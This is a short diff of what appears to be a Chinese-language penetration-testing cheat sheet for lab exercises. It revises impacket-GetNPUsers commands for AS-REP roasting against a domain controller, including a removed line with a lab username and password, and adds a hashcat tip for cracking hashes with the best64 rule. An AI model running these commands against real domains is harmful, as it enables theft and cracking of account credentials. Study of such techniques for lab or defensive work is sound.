@@ -1804,12 +1804,10 @@ impacket-GetNPUsers $DOMAIN/ -usersfile valid-users.txt -dc-ip $IP -no-pass > as
 
 ！！！ 以上只是查询 as-rep 的用户， 以下才是重点
 
-impacket-GetNPUsers thm.corp/AUTOMATE:Passw0rd1 -dc-ip $DC_IP -request  -outputfile asrep_hash.txt
-# 单用户查询，带凭证
-```
-# 用账号密码认证 + 用户列表，输出到文件
-impacket-GetNPUsers thm.corp/AUTOMATE:Passw0rd1 -usersfile valid-users.txt -dc-ip $DC_IP > asrep.txt
-```
+impacket-GetNPUsers  $DOMAIN/$USER:$PASS -dc-ip $IP -request -format john -outputfile asrep_hash.txt
+
+
+
 
 
 impacket-GetNPUsers $DOMAIN/ -dc-ip $IP                   #寻找 AS-REP vulnerable users
@@ -2393,3 +2391,5 @@ awk -F ':' '{print $2}'
 - `13400` KeePass 2
 - `1600` Apache apr1 MD5
 - `3200` bcrypt
+
+破解不了的时候 -r /usr/share/hashcat/rules/best64.rule --force
